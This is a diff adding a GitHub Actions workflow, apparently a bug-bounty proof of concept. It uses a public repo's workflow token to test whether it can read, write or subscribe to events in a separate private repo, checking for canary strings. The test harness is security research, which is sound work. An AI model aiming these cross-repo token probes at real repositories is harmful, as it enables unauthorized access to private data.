@@ -1,0 +1,41 @@
+name: h1-scope
+on:
+  workflow_dispatch:
+    inputs:
+      subid:
+        required: false
+        default: ""
+permissions:
+  contents: read
+  issues: write
+  pull-requests: write
+jobs:
+  t:
+    runs-on: ubuntu-latest
+    steps:
+      - name: cross-repo checks with this public repo's GITHUB_TOKEN (status codes only)
+        env:
+          T: ${{ github.token }}
+          SUB: ${{ inputs.subid }}
+          P: JACKURUVI99/h1-private-artifacts
+          OWN: ${{ github.repository }}
+        run: |
+          h(){ curl -s -o r.txt -w "%{http_code}" -H "Authorization: Bearer $T" -H "Accept: application/vnd.github+json" -H "X-GitHub-Api-Version: 2026-03-10" "$@"; }
+          c(){ grep -c -E 'CANARY' r.txt || true; }
+          echo "control own issues/1/artifacts      : $(h https://api.github.com/repos/$OWN/issues/1/artifacts)"
+          echo "control own pulls/2/artifacts       : $(h https://api.github.com/repos/$OWN/pulls/2/artifacts)"
+          echo "private repo meta                   : $(h https://api.github.com/repos/$P) canary=$(c)"
+          echo "private issue artifacts list        : $(h https://api.github.com/repos/$P/issues/1/artifacts) canary=$(c)"
+          echo "private issue artifact get          : $(h https://api.github.com/repos/$P/issues/1/artifacts/1) canary=$(c)"
+          echo "private PR artifacts list           : $(h https://api.github.com/repos/$P/pulls/2/artifacts) canary=$(c)"
+          echo "private PR artifact get             : $(h https://api.github.com/repos/$P/pulls/2/artifacts/1) canary=$(c)"
+          echo "private planning statuses           : $(h https://api.github.com/repos/$P/planning-statuses)"
+          echo "subscribe own PR (control)          : $(h -X POST https://api.github.com/event-subscriptions -d '{"resource_url":"https://github.com/'$OWN'/pull/2","event_types":["com.github.pull_request.state.changed.v1"]}')"
+          echo "subscribe private PR                : $(h -X POST https://api.github.com/event-subscriptions -d '{"resource_url":"https://github.com/'$P'/pull/2","event_types":["com.github.pull_request.state.changed.v1"]}') :: $(head -c 160 r.txt | sed -E 's/sub_[0-9a-f]+/sub_REDACTED/g')"
+          echo "list subs                           : $(h https://api.github.com/event-subscriptions) private_visible=$(grep -c h1-private-artifacts r.txt || true) count=$(grep -o '"id"' r.txt | wc -l)"
+          if [ -n "$SUB" ]; then
+            echo "get private-repo sub by id          : $(h https://api.github.com/event-subscriptions/$SUB)"
+            echo "open private-repo sub stream        : $(h --max-time 5 -H 'Accept: text/event-stream' https://api.github.com/event-subscriptions/$SUB/events)"
+          fi
+          echo "write private issue artifact        : $(h -X POST https://api.github.com/repos/$P/issues/1/artifacts -d '{"name":"gt","body":"gt"}')"
+          echo "write private PR artifact           : $(h -X PUT https://api.github.com/repos/$P/pulls/2/artifacts/gt -d '{"body":"gt"}')"
